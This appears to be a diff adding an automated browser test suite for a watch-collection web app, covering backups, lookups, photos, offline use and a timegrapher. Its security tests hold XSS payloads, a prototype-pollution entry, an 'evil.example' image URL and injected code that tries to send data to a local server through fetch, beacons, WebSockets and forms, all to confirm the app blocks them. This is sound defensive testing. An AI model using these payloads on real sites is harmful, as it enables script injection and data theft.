@@ -1,0 +1,204 @@
+# How the app works: backups, dates, lookups, photos, the question after a service, opening without internet, everyday taps, the Timegrapher.
+# python3 tests/app.py            everything (about 2 minutes)
+# python3 tests/app.py lookup     only the tests with „lookup“ in their name
+import array, json, math, random, tempfile, wave, zoneinfo
+from lib import *
+
+TICK = "document.querySelector('[data-save]').click()"
+VALUES = "['brand','model','ref','caliber','caseSize','jewels'].map(k=>k+'='+(document.getElementById('f_'+k)?.value??'')).join(' ')"
+photos = lambda w: w.get('photos') or ([w['photo']] if w.get('photo') else [])
+
+
+def plain(d):
+    """a backup without the photos' names, which are new in every phone"""
+    p = d.get('photos') or {}
+    return {w['id']: {k: [p.get(x) for x in v] if k == 'photos' else p.get(v) if k in ('photo', 'photoOrig', 'photoClean') else v for k, v in w.items()} for w in d['watches']}
+
+
+def backup(p, ok):
+    b, s = launch(p), Site(); a = App(b, s, box()); a.js("wristCheck('w5')"); a.wait(200); a.js("write('w2',{...app.watches.find(w=>w.id==='w2'),id:undefined,notes:'žluťoučký kůň “quotes” <b>&amp;</b> 時計'})"); a.wait(300)
+    def save(a):
+        with a.pg.expect_download() as d: a.js('void exportBackup()')
+        return json.loads(open(d.value.path(), encoding='utf-8').read())
+    one = save(a); ok('the backup holds everything', len(one['watches']) == 10 and len(one['photos']) == 6 and one['prefs'].get('name') == 'Test', (len(one['watches']), len(one['photos'])))
+    c = App(b, s, one); two = save(c); x, y = plain(one), plain(two)
+    ok('restored on another phone: the same watches', set(x) == set(y))
+    for i in x:
+        diff = [k for k in set(x[i]) | set(y.get(i, {})) if x[i].get(k) != y.get(i, {}).get(k)]; ok(f'{i}: nothing lost or changed', not diff, diff)
+    ok('settings', all(two['prefs'].get(k) == one['prefs'].get(k) for k in ('name', 'accent', 'currency')), two['prefs']); ok('no errors', not a.errors + c.errors, a.errors + c.errors)
+
+
+def dates(p, ok, zone):
+    """days stay the same days all around the world"""
+    b, s, d = launch(p), Site(), box(); a = App(b, s, d, timezone_id=zone); src = {w['id']: w for w in d['watches']}
+    w = a.watches()['w1']; ok('restored', sorted(w['worn']) == sorted(src['w1']['worn']) and sorted(e['d'] for e in w['events']) == sorted(e['d'] for e in src['w1']['events']) and w['acquired'] == src['w1']['acquired'], w['worn'])
+    a.js("wristCheck('w5')"); a.wait(300); now = datetime.datetime.now(zoneinfo.ZoneInfo(zone)).date().isoformat(); ok('a wrist check gets the local day', a.watches()['w5'].get('worn') == [now], (a.watches()['w5'].get('worn'), now))
+    a.js("(async()=>{const w={...app.watches.find(x=>x.id==='w1')};for(const k of['id','worn','events','lastService'])delete w[k];await write('w1',w)})()"); a.wait(300); a.js('t=>importWorn(t)', json.dumps(d)); a.wait(700)
+    w = a.watches()['w1']; ok('wrist log and Journal from a backup', sorted(w.get('worn') or []) == sorted(src['w1']['worn']) and {e['d'] for e in src['w1']['events']} <= {e['d'] for e in w.get('events') or []}, w.get('worn'))
+    r = a.js("['2026-02-28','2024-02-29','2000-01-01'].map(app.okYmd).join()+'|'+['2026-02-30','2025-02-29','2026-13-01','2026-1-1','',null,5].map(app.okYmd).join()"); ok('days that don’t exist are refused', r == 'true,true,true|' + ','.join(['false'] * 7), r)
+    ok('no errors', not a.errors, a.errors)
+
+
+def odd_files(p, ok):
+    """broken and doctored backups and photos"""
+    b, s, d = launch(p), Site(), box(); a = App(b, s, d); good = json.dumps(d); a.js("window.xss=0")
+    keep = lambda: {k: json.dumps(v, sort_keys=True) for k, v in a.watches().items() if k in {w['id'] for w in d['watches']}}; before = keep(); a.js("document.querySelector('.hprof').click()")
+    files = {'empty': '', 'not json': 'hello', 'list': '[]', 'null': 'null', 'no watches': '{"watches":[]}', 'cut off': good[:len(good) // 2], 'watches is text': '{"watches":"abc"}', 'odd watches': '{"watches":[null,5,"x"]}',
+             'proto': '{"watches":[{"__proto__":{"polluted":1},"id":"__proto__","brand":"P"}]}', 'same id twice': '{"watches":[{"id":"d1","brand":"A"},{"id":"d1","brand":"B"}]}', 'huge numbers': '{"watches":[{"id":"h1","brand":"H","paid":1e308,"year":"99999999999999999999"}]}'}
+    for name, text in files.items():
+        a.pg.set_input_files('#impfile', dict(name='x.json', mimeType='application/json', buffer=text.encode())); a.wait(250); a.js("document.querySelector('#confirm.open #cOk')?.click()"); a.wait(500); ok(name + ': the collection is untouched', keep() == before); a.js('hideToast()')
+        a.js("document.querySelector('#settingsView')?.offsetParent||document.querySelector('.hprof')?.click()")
+    ok('nothing leaked into the page', a.js('({}).polluted') is None)
+    bad = '"><img src=x onerror="window.xss=1"><svg onload="window.xss=1">'; w = {k: bad for k in ('brand', 'model', 'ref', 'notes', 'about', 'styles', 'caliber', 'source', 'serial', 'condition', 'functions')}
+    evil = [dict(w, id='x1', status='collection', worn=[day(-1), bad], events=[dict(id=bad, d=day(-3), k='note', n=bad), dict(id='q', d=bad, k=bad, n=bad)], specSources=['javascript:window.xss=1', bad], tg=[dict(at=bad, rate=bad, amp=bad, pos=bad)], photos=['p1', 'p2']), dict(w, id="'\"><img src=x onerror=window.xss=1>", status=bad)]
+    faces = ['data:image/png;base64,AAAA" onerror="window.xss=1', 'data:image/svg+xml;base64,PHN2Zz4=', 'data:image/svg+xml,<svg onload=window.xss=1>', 'https://evil.example/x.png', bad]
+    for i, face in enumerate(faces):
+        c = App(b, s, dict(app='watchbox', v=2, watches=evil, prefs=dict(currency='CZK' if face != bad else bad, name=bad, accent=bad, avatar=face), photos=dict(p1=face, p2=face)), csp=False); c.js('window.xss=0')
+        for t in ('home', 'collection', 'wishlist', 'sold', 'analytics'): c.js(f"document.querySelector('#tabs [data-tab={t}]').click()"); c.wait(120)
+        for t in ('overview', 'specs', 'journal'): c.js("showDetail('x1')"); c.wait(80); c.js(f"[...document.querySelectorAll('#panel [data-dtab={t}]')].find(b=>b.offsetParent)?.click()"); c.wait(80)
+        c.js("app.edit('x1')"); c.wait(300); c.leave(); c.js("document.querySelector('.hprof')?.click()"); c.wait(200); ok(f'doctored backup {i + 1}: no foreign code runs', c.js('window.xss') == 0 and not c.js('app.prefs.avatar'), (c.js('window.xss'), c.js('app.prefs.avatar'))); ok('  no errors', not c.errors, c.errors); c.close()
+    a.js("startAdd('name',{brand:'',model:'',ref:''})"); a.wait(400); svg = b'<svg xmlns="http://www.w3.org/2000/svg" width="300" height="300" onload="window.xss=1"><script>window.xss=1</script><rect width="300" height="300"/></svg>'
+    for name, kind, body, n in (('empty.jpg', 'image/jpeg', b'', 0), ('text.jpg', 'image/jpeg', b'hello', 0), ('drawing.svg', 'image/svg+xml', svg, None), ('thin.png', 'image/png', png(300, 20), None), ('huge.png', 'image/png', png(5000, 4000), None)):
+        k = a.js("document.querySelectorAll('#pgrid [data-pt]').length"); a.pg.set_input_files('#f_photo', dict(name=name, mimeType=kind, buffer=body)); a.wait(1500); m = a.js("document.querySelectorAll('#pgrid [data-pt]').length")
+        ok(f'photo {name}', m == k if n == 0 else m in (k, k + 1), (k, m, a.toast())); a.js('hideToast()')
+    ok('no script in a photo runs', a.js('window.xss') == 0); a.leave(); a.js("document.querySelector('#tabs [data-tab=analytics]').click()"); a.wait(400); ok('the app still works', a.js("document.querySelectorAll('.hday').length") > 20); ok('no errors', not a.errors, a.errors)
+
+
+def found(ref, caliber, brand='Seiko', **more):
+    return {'ok': True, 'data': {'brand': brand, 'model': 'Model ' + ref, 'ref': ref, 'caliber': caliber, 'caseSize': '40', 'styles': 'Diver', **more}, 'verified': ['brand', 'model', 'caliber', 'caseSize'], 'memory': [], 'sources': ['https://www.example.com/x']}
+
+
+def lookup(p, ok):
+    """the lookup in the editor: fills only empty fields, never mixes two watches up, says what happened"""
+    b, s = launch(p), Site(); a = App(b, s, specs=lambda q: None); say = lambda: a.text('#fillstat')
+    def answer(x, status=200): r, a.held = a.held, None; r.fulfill(status=status, content_type='application/json', body=json.dumps(x)); a.wait(400)
+    a.js("startAdd('ref','AAA111')"); a.wait(400); ok('a watch by its number is looked up', len(a.sent) == 1 and a.js('app.busy')); first = a.held
+    a.leave(); ok('closed: nothing is running', not a.js('app.busy')); a.js("startAdd('ref','BBB222')"); a.wait(400); ok('the next one is looked up at once', len(a.sent) == 2 and a.sent[-1]['ref'] == 'BBB222')
+    try: first.fulfill(status=200, content_type='application/json', body=json.dumps(found('AAA111', 'A-1')))
+    except Exception: pass
+    a.wait(300); ok('a late answer about the closed watch changes nothing', 'A-1' not in a.js(VALUES)); answer(found('BBB222', 'B-2')); ok('filled in', 'caliber=B-2' in a.js(VALUES), a.js(VALUES)); a.leave()
+    def typed(brand, model, ref=''):
+        a.js("startAdd('name',{brand:'',model:'',ref:''})"); a.wait(350)
+        if ref: a.pg.fill('#f_ref', ref)
+        a.pg.fill('#f_brand', brand); a.type('#f_model', model); a.wait(400)
+    typed('Omega', 'Seamaster', '1675'); answer(found('1675', '1575', 'Rolex')); ok('an answer about another brand fills nothing', 'caliber= caseSize= jewels=' in a.js(VALUES) and 'Rolex' in say(), a.js(VALUES))
+    n = len(a.sent); a.type('#f_brand', 'Rolex'); a.wait(500); ok('a corrected brand is looked up again', len(a.sent) == n + 1); a.js("(()=>{const e=document.querySelector('#f_caseSize');e.value='39';e.dispatchEvent(new Event('input',{bubbles:true}))})()"); answer(found('1675', '1575', 'Rolex', jewels='26')); v = a.js(VALUES); ok('what was typed meanwhile stays, the rest is filled', 'caliber=1575 caseSize=39 jewels=26' in v and 'model=Seamaster' in v, v)
+    a.js(TICK); a.wait(500); w = a.named('Seamaster'); ok('saved', len(w) == 1 and str(w[0]['caseSize']) == '39' and w[0]['caliber'] == '1575', w); a.leave()
+    typed('Tudor', 'Pelagos'); a.js(TICK); a.wait(500); ok('✓ during a lookup saves the watch', len(a.named('Pelagos')) == 1 and not a.js('app.busy')); a.leave()
+    for x, status, text in ((dict(ok=False, error='x'), 500, 'didn’t work'), (dict(ok=False, error='limit'), 429, 'used up'), (dict(ok=False, error='busy'), 429, 'Wait a minute')):
+        a.js("startAdd('ref','CCC333')"); a.wait(350); answer(x, status); ok(f'{x["error"]}: said at once', text in say() and not a.js('app.busy'), say()); a.leave()
+    a.js("startAdd('ref','DDD444')"); a.wait(350); a.held.abort(); a.wait(400); ok('no internet: said at once', 'No connection' in say(), say()); a.leave(); ok('no errors', not a.errors, a.errors); a.close()
+    s.html = s.html.replace('ctl.abort(),25000)', 'ctl.abort(),1200)'); a = App(b, s, specs=lambda q: None); a.js("startAdd('ref','EEE555')"); a.wait(2200); ok('no answer: said after the time limit', 'took too long' in say() and not a.js('app.busy'), say())
+    same = [('Omega', 'Seamaster', 'OMEGA', 'Seamaster 300'), ('IWC', '', 'IWC Schaffhausen', 'Pilot'), ('JLC', 'Reverso', 'Jaeger-LeCoultre', 'Reverso'), ('A. Lange & Söhne', '', 'A. Lange & Sohne', 'Saxonia'), ('G-Shock', 'DW-5600E', 'Casio', 'G-Shock DW-5600E'), ('', '', 'Rolex', 'GMT-Master')]
+    other = [('Omega', '', 'Rolex', 'GMT-Master'), ('Oris', '', 'Orient Star', 'Classic'), ('Seiko', 'Diver Automatic', 'Citizen', 'Promaster Diver Automatic'), ('Mido', '', 'Movado', 'Museum')]
+    r = a.js('l=>l.map(x=>otherBrand({brand:x[0],model:x[1]},{brand:x[2],model:x[3]}))', same + other); ok('the same brand written differently is recognised', r == [False] * len(same) + [True] * len(other), r)
+
+
+def photo_and_tick(p, ok):
+    """a photo and ✓ right after it, on a slow phone"""
+    b, s = launch(p), Site(); a = App(b, s, box()); a.cdp.send('Emulation.setCPUThrottlingRate', {'rate': 4}); small, large, fake = (dict(name='a.png', mimeType='image/png', buffer=png(600, 600)), dict(name='b.png', mimeType='image/png', buffer=png(4000, 3000)), dict(name='c.jpg', mimeType='image/jpeg', buffer=b'hello'))
+    opened = "document.querySelector('#sheet').classList.contains('open')&&!!document.querySelector('#wform')"; closed = f'!({opened})'
+    def quick(files, then=TICK, mode='add'):
+        a.js('m=>app.photo(m)', mode); a.js("c=>{document.querySelector('#f_photo').addEventListener('change',()=>(0,eval)(c),{once:true})}", then); a.pg.set_input_files('#f_photo', files)
+    def new(brand, model): a.js("startAdd('name',{brand:'',model:'',ref:''})"); a.wait(500); a.pg.fill('#f_brand', brand); a.pg.fill('#f_model', model)
+    new('Doxa', 'Sub 300'); quick(large); a.until(closed); a.wait(300); w = a.named('Sub 300'); ok('new watch: saved with the photo', len(w) == 1 and len(photos(w[0])) == 1, w)
+    n = a.js("id=>new Promise(r=>{const q=indexedDB.open('watchbox');q.onsuccess=()=>{const g=q.result.transaction('photos').objectStore('photos').get(id);g.onsuccess=()=>r(g.result?.size||0)}})", photos(w[0])[0]) if w and photos(w[0]) else 0; ok('the picture is stored', n > 1000, n)
+    def edit(files, i='w1', mode='add'): before = photos(a.watches()[i]); a.js('i=>app.edit(i)', i); a.wait(700); quick(files, mode=mode); a.until(closed); a.wait(300); return before, photos(a.watches()[i])
+    x, y = edit(small); ok('one more photo', y[:len(x)] == x and len(y) == len(x) + 1, (len(x), len(y))); x, y = edit([small, small, small]); ok('three more photos', len(y) == len(x) + 3, (len(x), len(y)))
+    x, y = edit(small, mode='replace'); ok('another photo in place of the shown one', len(y) == len(x) and y[0] != x[0] and y[1:] == x[1:], (len(x), len(y)))
+    x = photos(a.watches()['w2']); a.js("app.edit('w2')"); a.wait(700); quick(fake); a.until("document.querySelector('#toast').classList.contains('show')"); ok('not a photo: stays open and says so', a.js(opened) and 'isn’t a photo' in a.toast(), a.toast()); a.js(TICK); a.until(closed); ok('  ✓ works again', photos(a.watches()['w2']) == x)
+    a.js("app.edit('w2')"); a.wait(700); quick([small, fake, small]); a.until("document.querySelector('#toastMsg').textContent.includes('skipped')"); a.until(closed); a.wait(300); ok('two photos and a file that isn’t one', len(photos(a.watches()['w2'])) == len(x) + 2)
+    k = len(a.watches()); new('Nomos', 'Tangente'); quick(small, f'{TICK};{TICK};setTimeout(()=>{{{TICK}}},120)'); a.until(closed); a.wait(500); ok('three quick ✓: one watch', len(a.watches()) == k + 1, len(a.watches()) - k)
+    a.sent.clear(); k = len(a.watches()); a.js("async u=>{startAdd('photo',await (await fetch(u)).blob());" + TICK + "}", data_url(png(600, 600))); a.until(closed); a.wait(500); ok('Add → Photo and ✓ at once: one watch, no paid lookup', len(a.watches()) == k + 1 and not a.sent, (len(a.watches()) - k, len(a.sent)))
+    a.js("startAdd('name',{brand:'',model:'',ref:''})"); a.wait(500); a.js("app.photo('add')"); a.pg.set_input_files('#f_photo', small); a.wait(2500); ok('a photo without ✓ is recognised', len(a.sent) == 1 and a.sent[0].get('mode') == 'photo' and len(a.sent[0].get('image') or '') > 500, len(a.sent)); a.leave()
+    k = len(a.watches()); new('Oris', 'Aquis'); a.js("window.put=IDBObjectStore.prototype.put;IDBObjectStore.prototype.put=function(){if(this.name==='photos')throw new DOMException('full','QuotaExceededError');return put.apply(this,arguments)};0"); quick(small); a.until("document.querySelector('#pstat')?.textContent.includes('storage is full')"); ok('storage full: stays open and says so', a.js(opened) and len(a.watches()) == k)
+    a.js('IDBObjectStore.prototype.put=put;0'); a.js(TICK); a.until(closed); a.wait(300); ok('  ✓ later saves it', len(a.watches()) == k + 1); ok('no errors', not a.errors, a.errors)
+
+
+def service(p, ok):
+    """the question the day after a planned service"""
+    b, s, T = launch(p), Site(), datetime.datetime(2027, 1, 14, 9); D = lambda n: day(n, T.date())
+    ask = "document.querySelector('#confirm').classList.contains('open')?[document.querySelector('#cTitle').textContent,document.querySelector('#cCancel').textContent,document.querySelector('#cOk').textContent]:null"
+    def one(n, **k): return dict(dict(id='a', brand='Tissot', model='PRX', status='collection', styles='Sport', lastService='2024-05-02', events=[dict(id='o1', d='2024-05-02', k='service', n=''), dict(id='p1', d=D(n), k='service', n='New gaskets')]), **k)
+    def start(*ws): a = App(b, s, dict(app='watchbox', v=2, prefs=dict(currency='CZK'), watches=list(ws), photos={}), clock=T); a.wait(2600); return a
+    a = start(one(0)); ok('on the planned day: no question', a.js(ask) is None and a.js('app.due()') == []); a.close()
+    a = start(one(-1)); ok('the day after: asks', a.js(ask) == ['Was the service done?', 'Not yet', 'Done'], a.js(ask)); a.tap('#cOk'); a.wait(400); w = a.watches()['a']; ok('Done: it is the last service', w['lastService'] == D(-1) and len(w['events']) == 2, w['lastService'])
+    a.tap('#toastBtn'); a.wait(400); ok('Undo puts it back', a.watches()['a']['lastService'] == '2024-05-02'); a.close()
+    a = start(one(-1)); a.tap('#cCancel'); a.wait(400); ok('Not yet: asks for the new day', a.text('#jTitle') == 'New service date' and a.js("document.querySelector('#jnote').value") == 'New gaskets', a.text('#jTitle')); a.pg.fill('#jdate', D(20)); a.tap('#jOk'); a.wait(500)
+    w = a.watches()['a']; ok('  moved, the last service unchanged', w['lastService'] == '2024-05-02' and [e['d'] for e in w['events']] == ['2024-05-02', D(20)], w['events']); ok('  offers the calendar', (a.js(ask) or [''])[0] == 'Add to your calendar?', a.js(ask)); a.close()
+    quiet = [one(-1, id='s', status='sold'), one(-5, id='l', lastService=D(-1)), one(-1, id='n', lastService='', events=[dict(id='x', d=D(-1), k='battery', n='')]), one(0, id='o', lastService='', events=[dict(id='y', d='2024-12-01', k='service', n='')])]
+    a = start(*quiet); ok('sold, battery, older than the last service, long ago: no question', a.js(ask) is None and a.js('app.due()') == [], a.js('app.due()')); ok('no errors', not a.errors, a.errors)
+
+
+def opening(p, ok):
+    """no internet, an outage of GitHub, a slow server, half a file, a new version"""
+    b, s = launch(p), Site(); s.html = s.html.replace("&&location.protocol==='https:'", ''); whole = s.html; assert whole != SOURCE.replace(ANCHOR, HOOK + ANCHOR)
+    a = App(b, s); a.js('navigator.serviceWorker.ready.then(()=>1)'); a.pg.reload(); a.wait(800); a.js("write('k1',{brand:'Seiko',model:'Turtle',status:'collection',created:'2026-01-01'})"); a.wait(200)
+    def visit(url=None):
+        t = time.time()
+        try: a.pg.goto(url or s.url, timeout=25000, wait_until='commit'); a.pg.wait_for_function("document.readyState!=='loading'", timeout=20000); t = time.time() - t; a.wait(600)
+        except Exception as e: return False, 99, str(e)[:120]
+        return a.js("!!document.querySelector('#homeView .haddw')?.offsetParent"), t, a.js('document.body.innerText.slice(0,80)')
+    for mode in ('404', '500', 'off'):
+        for url in (s.url, s.home): s.mode = mode; x = visit(url); ok(f'{mode} at {url[-11:]}: opens from the phone', x[0], x); s.mode = 'ok'; visit()
+    s.mode = 'off'; visit(); ok('the watches are there without internet', len(a.watches()) == 1 and a.js("Promise.all(['icon-192.png','manifest.webmanifest'].map(f=>fetch(f).then(r=>r.status))).then(x=>x.join())") == '200,200'); s.mode = 'ok'
+    x = visit(s.home + 'nothing-here.html'); ok('an address that isn’t the app keeps its own error page', not x[0], x); visit()
+    s.mode = 'slow'; x = visit(); ok('a server that answers after 8 s: opens within about 3 s', x[0] and x[1] < 5, x); time.sleep(5.5); s.mode = 'ok'; visit()
+    s.html = whole[:len(whole) // 2]; visit(); s.mode = 'off'; x = visit(); ok('half a file on the server never replaces the whole one', x[0], x); s.mode, s.html = 'ok', whole; visit()
+    s.html = whole.replace('No grails yet.', 'No grails yet (v2).'); a.until("document.querySelector('#toast').classList.contains('show')&&document.querySelector('#toastMsg').textContent==='A new version is ready.'", 40); a.tap('#toastBtn'); a.wait(2000); ok('Reload in the notice brings the new version', a.js("document.documentElement.outerHTML.includes('(v2)')")); s.mode = 'off'; x = visit(); ok('  also without internet', x[0] and a.js("document.documentElement.outerHTML.includes('(v2)')"), x)
+    s.mode = 'ok'; visit(); s.mode = '500'; a.wait(14000); ok('an outage isn’t announced as a new version', not a.toast(), a.toast()); ok('no errors', not [e for e in a.errors if 'Unexpected end' not in e], a.errors)
+
+
+def stranger(p, ok):
+    """code smuggled into the page can't send anything out; the app's own things still work"""
+    b, s, hits = launch(p), Site(), []
+    class Far(http.server.BaseHTTPRequestHandler):
+        def log_message(self, *a): pass
+        def do_GET(self): hits.append(self.path); self.send_response(200); self.send_header('Content-Type', 'image/png'); self.send_header('Access-Control-Allow-Origin', '*'); self.end_headers()
+        do_POST = do_GET
+    far = http.server.ThreadingHTTPServer(('127.0.0.1', 0), Far); threading.Thread(target=far.serve_forever, daemon=True).start(); a = App(b, s, csp=False)
+    try_all = """async E=>{const d=document.createElement('div');document.body.append(d);d.innerHTML=`<iframe src="${E}/frame"></iframe><img src="${E}/img"><form id=ff action="${E}/form" method=post target=_blank><input name=a value=1></form><div style="background:url(${E}/css);width:9px;height:9px"></div>`;
+      try{await fetch(E+'/fetch',{method:'POST',body:'data',mode:'no-cors'})}catch(e){}try{navigator.sendBeacon(E+'/beacon','data')}catch(e){}new Image().src=E+'/new-image?d=1';try{new WebSocket(E.replace('http','ws')+'/ws')}catch(e){}try{HTMLFormElement.prototype.submit.call(document.querySelector('#ff'))}catch(e){}}"""
+    a.js(try_all, f'http://127.0.0.1:{far.server_port}'); a.wait(1200); ok('nothing reached the stranger', not hits, hits)
+    x = App(b, s, box(), specs=lambda q: found('SPB1', 'C-1')); x.js("startAdd('ref','SPB1')"); x.wait(700); ok('the lookup works', 'caliber=C-1' in x.js(VALUES), x.js(VALUES)); x.leave(); ok('photos are shown', x.js("(()=>{const i=[...document.querySelectorAll('#homeView img')];return i.length>3&&i.every(e=>e.complete&&e.naturalWidth>0)})()")); ok('the app itself breaks none of its rules', not x.errors, x.errors)
+
+
+def everyday(p, ok, w, h):
+    """add, find, edit, wear, buy, sell, delete, bring back, compare, only with real taps"""
+    b, s = launch(p), Site(); a = App(b, s, box(), w=w, h=h); n = len(a.watches())
+    a.tap('.hbig .haddw, .haddw[data-add]'); a.wait(300); a.tap('#addmenu [data-addby=manual]'); a.wait(600); a.type('#f_brand', 'Oris'); a.type('#f_model', 'Big Crown'); a.tap('[data-save]'); a.wait(700); ok('added by hand', len(a.named('Big Crown')) == 1); a.leave()
+    a.pg.fill('#hq', 'big cr'); a.wait(300); ok('found on Home', 'Big Crown' in a.text('#hres'), a.text('#hres')); a.pg.fill('#hq', ''); a.tab('collection'); a.tap('.card', 'Big Crown'); a.wait(600); a.tap('#panel [data-edit]'); a.wait(600); a.type('#f_paid', '12 500'); a.tap('[data-save]'); a.wait(600); ok('price edited', str(a.named('Big Crown')[0].get('paid')) == '12500', a.named('Big Crown')[0].get('paid')); a.leave()
+    a.tab('home'); a.tap('.hwlog'); a.wait(600); a.tap('[data-wsadd]', 'Big Crown'); a.wait(500); ok('worn today', a.named('Big Crown')[0].get('worn') == [day()], a.named('Big Crown')[0].get('worn')); a.js('wsClose()'); a.wait(500)
+    a.tab('analytics'); ok('in the Wrist log', 'Big Crown' in a.text('#analyticsView')); a.tap('[data-hcal=year]'); a.wait(400); a.tap('[data-hcal=month]'); a.wait(400)
+    a.tab('wishlist'); a.tap('.card', 'Ranger'); a.wait(600); a.tap('#panel [data-bought]'); a.wait(400); a.tap('#pOk'); a.wait(500); ok('bought', a.watches()['w6']['status'] == 'collection'); a.leave()
+    a.tab('collection'); a.tap('.card[data-id=w3]'); a.wait(600); a.tap('#panel [data-sold]'); a.wait(400); a.js("[...document.querySelectorAll('.confirm.open .okb,.confirm.open #cOk')].find(b=>b.offsetParent)?.click()"); a.wait(500); ok('sold', a.watches()['w3']['status'] == 'sold', a.watches()['w3']['status']); a.leave()
+    a.tab('collection'); a.tap('.card', 'Big Crown'); a.wait(600); a.tap('#panel [data-edit]'); a.wait(600); a.js("document.querySelector('#panel [data-del]').scrollIntoView({block:'center'})"); a.wait(200); a.tap('#panel [data-del]'); a.wait(400); a.tap('#cOk'); a.wait(600); ok('deleted', a.named('Big Crown')[0]['status'] == 'deleted')
+    a.tab('home'); a.tap('.hprof'); a.wait(500); a.tap('[data-trash]'); a.wait(600); a.tap('.trow [data-restorew]'); a.wait(500); ok('brought back from Recently deleted', sum(x['status'] == 'deleted' for x in a.watches().values()) == 1); a.leave()
+    a.tap('[data-pback]'); a.wait(400); a.tab('collection'); a.tap('#viewBtn'); a.wait(400)
+    for k in a.js("[...document.querySelectorAll('#vmenu [data-sort]')].map(x=>x.dataset.sort)"): a.js("document.querySelector('#vmenu').classList.contains('open')||toggleMenu(true)"); a.wait(350); a.tap(f'#vmenu [data-sort="{k}"]'); a.wait(350); ok('sorted by ' + k, a.js("document.querySelectorAll('#grid .card').length") >= 6)
+    a.js('toggleMenu(false)'); a.tap('#sfilter [data-stf="Diver"]'); a.wait(300); m = a.js("document.querySelectorAll('#grid .card[data-id]').length"); ok('filtered by type', m == sum(x['status'] == 'collection' and 'Diver' in x.get('styles', '') for x in a.watches().values()), m); a.tap('.sfclear'); a.wait(300)
+    a.tap('#cmpTop'); a.wait(600); a.tap('[data-cmptog]', 'Seastar'); a.wait(150); a.tap('[data-cmptog]', 'DS Action'); a.wait(150); a.tap('[data-cmpgo]'); a.wait(600); ok('compared', 'Seastar' in a.text('#panel') and 'DS Action' in a.text('#panel') and a.js("document.querySelectorAll('#panel .crow').length") > 10); a.tap('[data-cmpback]'); a.wait(500)
+    ok('nothing got lost', len(a.watches()) == n + 1, len(a.watches()) - n); ok('no errors', not a.errors, a.errors)
+
+
+def sound(path, rate, amp, bph=28800, lift=52, sec=24, fs=48000):
+    """the ticking of a made-up watch as a sound file"""
+    r = random.Random(1); x = array.array('f', bytes(4 * fs * sec)); per, tp = 3600 / bph / (1 + rate / 86400), 7200 / bph / math.pi * math.asin(lift / (2 * amp)); beats = 2 * (int((sec - .1) / per) // 2); per = sec / round(sec / per / 2) / 2 if False else per
+    def burst(t, a, f, dec):
+        i0 = int(t * fs)
+        for i in range(max(0, i0), min(len(x), i0 + int(fs * dec * 8))): u = max(0, i / fs - t); x[i] += a * math.exp(-u / dec) * math.sin(2 * math.pi * f * u) * (.6 + .8 * r.random())
+    for k in range(beats): t = .03 + k * per; burst(t, .3, 4200, .0004); burst(t + .0018, .5, 5200, .0005); burst(t + tp, 1, 3800, .0006)
+    y = array.array('h', (int(max(-1, min(1, v * .6 + .004 * (r.random() - .5))) * 32000) for v in x))
+    with wave.open(path, 'wb') as f: f.setparams((1, 2, fs, 0, 'NONE', '')); f.writeframes(y.tobytes())
+
+
+def timegrapher(p, ok):
+    """the whole way through the app: microphone → result → saved with a watch"""
+    f = tempfile.mktemp(suffix='.wav'); sound(f, 6, 280); b, s = launch(p, '--use-fake-ui-for-media-stream', '--use-fake-device-for-media-stream', f'--use-file-for-fake-audio-capture={f}', '--autoplay-policy=no-user-gesture-required'), Site()
+    a = App(b, s, box()); a.tab('timegrapher'); a.tap('[data-tgrun]'); a.until('app.tg.snap?.S?.res', 25); a.wait(9000); r = a.js('(({rate,amp,be})=>({rate,amp,be,bph:app.tg.snap.S.bph}))(app.tg.snap.S.res)')
+    ok('beat rate found', r['bph'] == 28800, r); ok('rate', abs(r['rate'] - 6) < 1.5, r); ok('amplitude', abs(r['amp'] - 280) < 15, r); ok('beat error', abs(r['be']) < .3, r); a.tap('[data-tgrun]'); a.wait(500)
+    ok('no errors', not a.errors, a.errors); os.remove(f)
+
+
+JOBS = [(opening, ()), (photo_and_tick, ()), (lookup, ()), (odd_files, ()), (everyday, (390, 844)), (everyday, (320, 568)), (service, ()), (timegrapher, ()), (backup, ()), (stranger, ())] + [(dates, (z,)) for z in ('Pacific/Kiritimati', 'Pacific/Apia', 'Pacific/Pago_Pago', 'Europe/Bratislava')]
+if __name__ == '__main__': run('app', JOBS)
